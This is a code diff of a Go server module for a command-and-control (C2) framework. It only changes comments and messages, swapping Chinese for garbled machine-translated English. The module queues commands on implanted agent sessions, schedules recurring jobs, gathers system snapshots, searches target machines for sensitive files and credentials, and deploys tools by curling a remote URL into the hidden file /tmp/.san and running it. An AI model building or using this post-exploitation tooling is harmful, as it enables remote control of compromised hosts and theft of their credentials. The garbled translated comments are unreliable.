@@ -1,9 +1,9 @@
 package server
 
-// c2_upgrade.go — C2 第一批升级（参考 github-C2 功能面，基于 goc2 exec 通道实现）：
-//   定时任务（schedule） / Kill Switch / 系统信息快照 / 敏感文件搜集 /
-//   扫描下发（fscan/nmap 参数化） / 审计日志
-// 全部走 exec 通用通道，结果落 c2_audit 表。
+// c2_upgrade.go — C2 firstbatchupgradelevel（reference github-C2 featureface，baseat goc2 exec passwayimplement）：
+//   scheduledtask（schedule） / Kill Switch / systeminformationsnapshot / sensitivefile搜collect /
+//   scanbelowsend（fscan/nmap parametertransform） / auditlog
+// allgo exec passusepassway，resultfall c2_audit table。
 
 import (
 	"database/sql"
@@ -14,9 +14,9 @@ import (
 	"time"
 )
 
-// ---- 审计日志 ----
+// ---- auditlog ----
 
-// ensureC2AuditTable 幂等建表。
+// ensureC2AuditTable 幂etcbuildtable。
 func (s *Server) ensureC2AuditTable() {
 	_, _ = s.m.PG().Exec(`CREATE TABLE IF NOT EXISTS c2_audit (
 		id BIGSERIAL PRIMARY KEY,
@@ -28,13 +28,13 @@ func (s *Server) ensureC2AuditTable() {
 	)`)
 }
 
-// c2Audit 写审计。
+// c2Audit writeaudit。
 func (s *Server) c2Audit(sessionID, hostname, action, detail string) {
 	_, _ = s.m.PG().Exec(`INSERT INTO c2_audit (session_id, hostname, action, detail) VALUES ($1,$2,$3,$4)`,
 		sessionID, hostname, action, truncateStr(detail, 2000))
 }
 
-// GET /api/tools/c2/audit?limit=50 — 审计日志列表。
+// GET /api/tools/c2/audit?limit=50 — auditlogcolumntable。
 func (s *Server) c2AuditList(w http.ResponseWriter, r *http.Request) {
 	s.ensureC2AuditTable()
 	limit := parseIntDefault(r.URL.Query().Get("limit"), 50)
@@ -70,9 +70,9 @@ func (s *Server) c2AuditList(w http.ResponseWriter, r *http.Request) {
 	writeJSON(w, 200, map[string]any{"data": out})
 }
 
-// ---- 定时任务（Agent 侧 cron / systemd timer）----
+// ---- scheduledtask（Agent side cron / systemd timer）----
 
-// POST /api/tools/c2/schedule — 添加/列出/删除定时任务。
+// POST /api/tools/c2/schedule — append/columnoutput/deletescheduledtask。
 // action: add {interval_sec, cmd} / ls / rm {job_id} / clear
 func (s *Server) c2Schedule(w http.ResponseWriter, r *http.Request) {
 	var b struct {
@@ -87,16 +87,16 @@ func (s *Server) c2Schedule(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	if b.SessionID == "" {
-		writeErr(w, 400, "session_id 必填")
+		writeErr(w, 400, "session_id required")
 		return
 	}
 	if b.Action == "add" {
 		if b.IntervalSec < 10 {
-			writeErr(w, 400, "间隔最少 10 秒")
+			writeErr(w, 400, "intervalmost少 10 second")
 			return
 		}
 		if b.Cmd == "" {
-			writeErr(w, 400, "命令必填")
+			writeErr(w, 400, "commandrequired")
 			return
 		}
 	}
@@ -107,20 +107,20 @@ func (s *Server) c2Schedule(w http.ResponseWriter, r *http.Request) {
 	}
 	result, err := s.c2ExecAndWait(r, b.SessionID, cmd)
 	if err != nil {
-		writeErr(w, 502, "执行失败: "+err.Error())
+		writeErr(w, 502, "executionfailed: "+err.Error())
 		return
 	}
 	s.c2Audit(b.SessionID, "", "schedule_"+b.Action, fmt.Sprintf("interval=%d cmd=%s", b.IntervalSec, b.Cmd))
-	s.c2GraphAction(b.SessionID, "schedule", "定时任务 "+b.Action+"："+truncateStr(b.Cmd, 60), result, err == nil)
+	s.c2GraphAction(b.SessionID, "schedule", "scheduledtask "+b.Action+"："+truncateStr(b.Cmd, 60), result, err == nil)
 	writeJSON(w, 200, map[string]any{"data": map[string]any{"output": result}})
 }
 
 // ---- Kill Switch ----
 
-// POST /api/tools/c2/kill — 紧急停机：向所有/指定会话下发 kill。
+// POST /api/tools/c2/kill — 紧急stopmachine：towardsall/pointsetsessionbelowsend kill。
 func (s *Server) c2KillSwitch(w http.ResponseWriter, r *http.Request) {
 	var b struct {
-		SessionID string `json:"session_id"` // 空=全部
+		SessionID string `json:"session_id"` // empty=all
 	}
 	_ = json.NewDecoder(r.Body).Decode(&b)
 
@@ -152,47 +152,47 @@ func (s *Server) c2KillSwitch(w http.ResponseWriter, r *http.Request) {
 	writeJSON(w, 200, map[string]any{"data": results})
 }
 
-// ---- 系统信息快照 ----
+// ---- systeminformationsnapshot ----
 
-// POST /api/tools/c2/sysinfo — 采集全量系统信息。
+// POST /api/tools/c2/sysinfo — 采collectfullvolumesysteminformation。
 func (s *Server) c2Sysinfo(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		SessionID string `json:"session_id"`
 	}
 	if err := json.NewDecoder(r.Body).Decode(&b); err != nil || b.SessionID == "" {
-		writeErr(w, 400, "session_id 必填")
+		writeErr(w, 400, "session_id required")
 		return
 	}
 	cmds := c2SysinfoCmds(s.c2IsWin(r.Context(), b.SessionID))
 	var sb strings.Builder
-	sb.WriteString("===== 系统信息快照 =====\n\n")
+	sb.WriteString("===== systeminformationsnapshot =====\n\n")
 	for _, c := range cmds {
 		out, err := s.c2ExecAndWait(r, b.SessionID, c)
 		if err != nil {
-			sb.WriteString(fmt.Sprintf("--- %s ---\n[错误] %s\n\n", c, err.Error()))
+			sb.WriteString(fmt.Sprintf("--- %s ---\n[error] %s\n\n", c, err.Error()))
 			continue
 		}
 		sb.WriteString(fmt.Sprintf("--- %s ---\n%s\n\n", c, out))
 	}
 	s.c2Audit(b.SessionID, "", "sysinfo", "")
-	s.c2GraphAction(b.SessionID, "collect", "系统信息采集", truncateStr(sb.String(), 1500), true)
+	s.c2GraphAction(b.SessionID, "collect", "systeminformation采collect", truncateStr(sb.String(), 1500), true)
 	writeJSON(w, 200, map[string]any{"data": map[string]any{"report": sb.String()}})
 }
 
-// ---- 敏感文件搜集 ----
+// ---- sensitivefile搜collect ----
 
-// POST /api/tools/c2/sensitive — 扫描目标机上的敏感文件与凭据。
+// POST /api/tools/c2/sensitive — scantargetmachineaboveofsensitivefileandcredential。
 func (s *Server) c2Sensitive(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		SessionID string `json:"session_id"`
 	}
 	if err := json.NewDecoder(r.Body).Decode(&b); err != nil || b.SessionID == "" {
-		writeErr(w, 400, "session_id 必填")
+		writeErr(w, 400, "session_id required")
 		return
 	}
 	cmds := c2SensitiveCmds(s.c2IsWin(r.Context(), b.SessionID))
 	var sb strings.Builder
-	sb.WriteString("===== 敏感文件扫描 =====\n\n")
+	sb.WriteString("===== sensitivefilescan =====\n\n")
 	for _, c := range cmds {
 		out, err := s.c2ExecAndWait(r, b.SessionID, c)
 		if err != nil {
@@ -203,29 +203,29 @@ func (s *Server) c2Sensitive(w http.ResponseWriter, r *http.Request) {
 		}
 	}
 	s.c2Audit(b.SessionID, "", "sensitive_scan", "")
-	s.c2GraphAction(b.SessionID, "collect", "敏感文件扫描", truncateStr(sb.String(), 1500), true)
+	s.c2GraphAction(b.SessionID, "collect", "sensitivefilescan", truncateStr(sb.String(), 1500), true)
 	writeJSON(w, 200, map[string]any{"data": map[string]any{"report": sb.String()}})
 }
 
-// ---- 扫描下发 ----
+// ---- scanbelowsend ----
 
-// POST /api/tools/c2/scan — 下载扫描工具到目标机并执行。
+// POST /api/tools/c2/scan — downloadscantooltotargetmachineandexecution。
 func (s *Server) c2ScanDeploy(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		SessionID string `json:"session_id"`
-		URL       string `json:"url"`    // 工具下载 URL（fscan/nmap 等）
-		Args      string `json:"args"`   // 命令行参数
+		URL       string `json:"url"`    // tooldownload URL（fscan/nmap etc）
+		Args      string `json:"args"`   // commandrowparameter
 		Action    string `json:"action"` // deploy_run / run / stop
 	}
 	if err := json.NewDecoder(r.Body).Decode(&b); err != nil || b.SessionID == "" {
-		writeErr(w, 400, "session_id 必填")
+		writeErr(w, 400, "session_id required")
 		return
 	}
 	var cmd string
 	switch b.Action {
 	case "deploy_run":
 		if b.URL == "" {
-			writeErr(w, 400, "工具 URL 必填")
+			writeErr(w, 400, "tool URL required")
 			return
 		}
 		cmd = fmt.Sprintf(`curl -sL '%s' -o /tmp/.san && chmod +x /tmp/.san && /tmp/.san %s`,
@@ -240,33 +240,33 @@ func (s *Server) c2ScanDeploy(w http.ResponseWriter, r *http.Request) {
 	}
 	result, err := s.c2ExecAndWait(r, b.SessionID, cmd)
 	if err != nil {
-		writeErr(w, 502, "执行失败: "+err.Error())
+		writeErr(w, 502, "executionfailed: "+err.Error())
 		return
 	}
 	s.c2Audit(b.SessionID, "", "scan_"+b.Action, b.Args)
 	writeJSON(w, 200, map[string]any{"data": map[string]any{"output": result}})
 }
 
-// ---- 报告生成 ----
+// ---- reportgenerate ----
 
-// GET /api/tools/c2/report?session_id= — 汇总该会话的系统信息+敏感文件+命令历史。
+// GET /api/tools/c2/report?session_id= — summarythissessionofsysteminformation+sensitivefile+commandhistory。
 func (s *Server) c2Report(w http.ResponseWriter, r *http.Request) {
 	sid := r.URL.Query().Get("session_id")
 	if sid == "" {
-		writeErr(w, 400, "session_id 必填")
+		writeErr(w, 400, "session_id required")
 		return
 	}
-	// 拉取该会话全部任务结果
+	// pullgetthissessionalltaskresult
 	tasks, err := c2Client().ListTasks(r.Context(), sid, nil)
 	if err != nil {
-		writeErr(w, 502, "查询失败: "+err.Error())
+		writeErr(w, 502, "checkinquirefailed: "+err.Error())
 		return
 	}
 	var sb strings.Builder
-	sb.WriteString("# C2 会话报告\n\n")
-	sb.WriteString(fmt.Sprintf("> 会话: `%s`\n> 生成时间: %s\n\n", sid, time.Now().Format("2006-01-02 15:04:05")))
+	sb.WriteString("# C2 sessionreport\n\n")
+	sb.WriteString(fmt.Sprintf("> session: `%s`\n> generatewhentime: %s\n\n", sid, time.Now().Format("2006-01-02 15:04:05")))
 
-	// 统计
+	// systemcount
 	total := len(tasks)
 	execCount := 0
 	for _, t := range tasks {
@@ -276,10 +276,10 @@ func (s *Server) c2Report(w http.ResponseWriter, r *http.Request) {
 			}
 		}
 	}
-	sb.WriteString(fmt.Sprintf("## 概览\n\n- 任务总数: %d\n- 命令执行: %d\n\n", total, execCount))
+	sb.WriteString(fmt.Sprintf("## 概览\n\n- tasktotalcount: %d\n- commandexecution: %d\n\n", total, execCount))
 
-	// 命令历史
-	sb.WriteString("## 命令历史\n\n")
+	// commandhistory
+	sb.WriteString("## commandhistory\n\n")
 	for _, t := range tasks {
 		m, ok := t.(map[string]any)
 		if !ok {
@@ -296,12 +296,12 @@ func (s *Server) c2Report(w http.ResponseWriter, r *http.Request) {
 		sb.WriteString(fmt.Sprintf("### %s — `%s`\n\n```\n%s\n```\n\n", createdAt, cmd, truncateStr(output, 500)))
 	}
 
-	// 审计
+	// audit
 	rows, _ := s.m.PG().Query(`SELECT action, COALESCE(detail,''), created_at FROM c2_audit
 		WHERE session_id=$1 ORDER BY id DESC LIMIT 20`, sid)
 	if rows != nil {
 		defer rows.Close()
-		sb.WriteString("\n## 审计记录\n\n")
+		sb.WriteString("\n## auditrecord\n\n")
 		for rows.Next() {
 			var action, detail string
 			var ts sql.NullTime
@@ -319,16 +319,16 @@ func (s *Server) c2Report(w http.ResponseWriter, r *http.Request) {
 
 // ---- 辅助 ----
 
-// c2ExecAndWait 在 handler 中同步执行命令并等待结果。
+// c2ExecAndWait in handler insyncexecutioncommandandetcwaitresult。
 func (s *Server) c2ExecAndWait(r *http.Request, sessionID, cmd string) (string, error) {
 	tid, err := c2Client().EnqueueTask(r.Context(), sessionID, "exec", map[string]any{"cmd": cmd})
 	if err != nil {
 		return "", err
 	}
 	if tid == "" {
-		return "", fmt.Errorf("无 taskId")
+		return "", fmt.Errorf("no taskId")
 	}
-	// 轮询
+	// roundinquire
 	deadline := time.Now().Add(30 * time.Second)
 	for time.Now().Before(deadline) {
 		time.Sleep(600 * time.Millisecond)
@@ -353,5 +353,5 @@ func (s *Server) c2ExecAndWait(r *http.Request, sessionID, cmd string) (string, 
 			}
 		}
 	}
-	return "", fmt.Errorf("30s 超时")
+	return "", fmt.Errorf("30s timeout")
 }
